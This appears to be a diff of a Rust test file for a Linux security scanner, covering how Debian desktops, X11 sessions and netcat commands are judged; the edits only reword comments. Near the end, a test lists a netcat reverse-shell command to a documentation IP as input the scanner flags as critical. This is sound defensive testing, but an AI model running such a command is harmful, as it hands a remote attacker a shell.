@@ -1,6 +1,6 @@
-//! The desktops Debian's installer offers (GNOME, Xfce, KDE, Cinnamon, MATE, LXDE, LXQt), and
-//! Sway and i3: what their file managers run, their screen locks and add-ons, and what an X11
-//! session means. Made up in temporary folders.
+//! The desktops Debian's installer offers (GNOME, Xfce, KDE, Cinnamon, MATE, LXDE, LXQt), plus Sway
+//! and i3: what their file managers run, their screen locks and add-ons, and what an X11 session
+//! means. Made up in temporary folders.
 
 use md5::{Digest, Md5};
 use scanner::baseline::Baseline;
@@ -32,7 +32,7 @@ fn link(root: &Path, abs: &str, target: &str) {
     symlink(target, p).expect("link");
 }
 
-/// A compiled program of the person's own.
+/// A compiled program of the user's own.
 fn program(root: &Path, abs: &str) {
     let mut bytes = b"\x7fELF".to_vec();
     bytes.resize(4000, 7);
@@ -40,7 +40,7 @@ fn program(root: &Path, abs: &str) {
     fs::set_permissions(root.join(&abs[1..]), fs::Permissions::from_mode(0o755)).expect("chmod");
 }
 
-/// Files that a package installed, recorded as dpkg does.
+/// Files that a package installed, recorded as dpkg records them.
 fn package(root: &Path, name: &str, files: &[(&str, &str)]) {
     let list: String = files.iter().map(|(path, _)| format!("{path}\n")).collect();
     write(root, &format!("/var/lib/dpkg/info/{name}.list"), list);
@@ -63,7 +63,7 @@ fn package(root: &Path, name: &str, files: &[(&str, &str)]) {
     }
 }
 
-/// A program the person runs in a session of this kind.
+/// A program the user runs in a session of this type.
 fn process(root: &Path, pid: u32, exe: &str, session: &str, desktop: &str, sockets: &[u64]) {
     let base = format!("/proc/{pid}");
     let name = exe.rsplit('/').next().expect("name");
@@ -82,7 +82,7 @@ fn process(root: &Path, pid: u32, exe: &str, session: &str, desktop: &str, socke
     }
 }
 
-/// A computer with a graphical desktop and one person.
+/// A computer with a graphical desktop and one user.
 fn machine(root: &Path) {
     write(root, "/etc/passwd", "root:x:0:0:root:/root:/bin/bash\nanna:x:1000:1000::/home/anna:/bin/bash\n");
     write(root, "/usr/share/xsessions/desktop.desktop", "[Desktop Entry]\nExec=startdesktop\n");
@@ -114,7 +114,7 @@ fn one<'a>(report: &'a Report, rule: &str, about: &str) -> &'a Finding {
     found[0]
 }
 
-/// What the desktop and its settings give rise to, Medium or more.
+/// The findings caused by the desktop and its settings, Medium or more severe.
 fn serious(report: &Report) -> Vec<&Finding> {
     report
         .findings
@@ -138,7 +138,7 @@ fn ordinary_files_of_every_desktop_raise_nothing_serious() {
             ("/usr/share/gnome-shell/extensions/dock@example.org/metadata.json", "{}"),
         ],
     );
-    // compiled while the package was installed
+    // compiled when the package was installed
     write(root, "/usr/share/gnome-shell/extensions/dock@example.org/schemas/gschemas.compiled", "x");
     write(root, "/home/anna/.config/lxqt/session.conf", "[General]\nwindow_manager=openbox\n");
     write(root, "/home/anna/.config/lxqt/globalkeyshortcuts.conf", "[Meta%2BE.1]\nExec=pcmanfm-qt, --new-window\n");
@@ -194,7 +194,7 @@ fn the_defaults_a_desktop_copies_at_first_login_are_not_new_files() {
     for (path, _) in &copies {
         assert!(!report.inventory.persistence_files.contains_key(*path), "{path}");
     }
-    // one command of one's own, and the file is watched
+    // one command of the user's own, and the file is watched
     write(root, copies[1].0, format!("{keys}[Meta%2BU.2]\nExec=true\n"));
     write(root, copies[3].0, format!("{lxde}@true\n"));
     let report = scan(root);
@@ -433,7 +433,7 @@ fn an_x11_session_is_explained_and_typing_tools_weigh_more_there() {
     let report = scan(root);
     let tool = one(&report, "DESK-INPUT-INJECT", "xdotool");
     assert!(tool.severity == Severity::Medium && tool.evidence.contains("an X11 session is running"), "{tool:?}");
-    // another program that names the same desktop otherwise makes no second finding
+    // another program that names the same desktop differently causes no second finding
     process(root, 43, "/usr/bin/ls", "x11", "Cinnamon", &[]);
     assert_eq!(found(&scan(root), "DESK-X11-SESSION", "anna").len(), 1);
     fs::remove_dir_all(root.join("proc/43")).expect("remove");
@@ -477,7 +477,7 @@ fn names_and_rights_that_debians_own_programs_have_are_no_news() {
         judge_capabilities(&ctx, "/usr/bin/slock", &["cap_setuid"], "", &mut col);
         col.findings.len()
     };
-    // what the package ships, with its own rights: quiet; any other right is not
+    // what the package ships, with its own capabilities: quiet; any other capability is not
     assert_eq!(judge(), 1);
     write(root, "/usr/bin/slock", "replaced");
     assert_eq!(judge(), 2);
@@ -488,7 +488,7 @@ fn netcat_is_judged_by_its_own_options() {
     let cfg = Config::default();
     let critical =
         |command: &str| analyze_command(command, &cfg).iter().any(|issue| issue.severity == Severity::Critical);
-    // cloud-init's units, as Debian ships them: the -c is the shell's
+    // cloud-init's units, as Debian ships them: the -c belongs to the shell
     assert!(!critical("sh -c 'echo \"start\" | nc -Uu -W1 /run/cloud-init/share/config.sock -s /run/cloud-init/share/config-return.sock | sh'"));
     for command in [
         "nc -e /bin/sh 203.0.113.9 4444",
